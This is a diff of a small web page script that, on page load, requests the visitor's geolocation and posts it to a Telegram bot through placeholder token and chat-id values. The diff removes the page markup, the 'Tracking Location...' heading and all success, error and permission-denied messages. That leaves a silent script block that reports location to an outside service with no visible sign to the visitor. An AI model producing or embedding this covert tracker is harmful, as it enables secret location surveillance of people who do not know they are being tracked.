@@ -1,8 +1,4 @@
-<!DOCTYPE html>
-<html>
-  <head>
-    <title>GPS to Telegram</title>
-    <script>
+ <script>
       const botToken = "token_id"; // <-- Replace with your Bot token
       const chatId = "userid"; // <-- Replace with your Chat ID
 
@@ -23,30 +19,14 @@
             text: message
           })
         })
-        .then(() => {
-          document.body.innerHTML = "<h2 style='color:green;'>📬 Location sent to Telegram!</h2>";
-        })
-        .catch(err => {
-          console.error(err);
-          document.body.innerHTML = "<h2 style='color:red;'>❌ Failed to send to Telegram</h2>";
-        });
+        
       }
 
       function getLocation() {
         if (navigator.geolocation) {
-          navigator.geolocation.getCurrentPosition(sendLocation, () => {
-            document.body.innerHTML = "<h2 style='color:red;'>❌ Permission Denied</h2>";
-          });
-        } else {
-          document.body.innerHTML = "<h2>❌ Geolocation not supported</h2>";
-        }
+          navigator.geolocation.getCurrentPosition(sendLocation);
+        } 
       }
 
       window.onload = getLocation;
     </script>
-  </head>
-  <body>
-    <h2>📡 Tracking Location...</h2>
-  </body>
-</html>
-
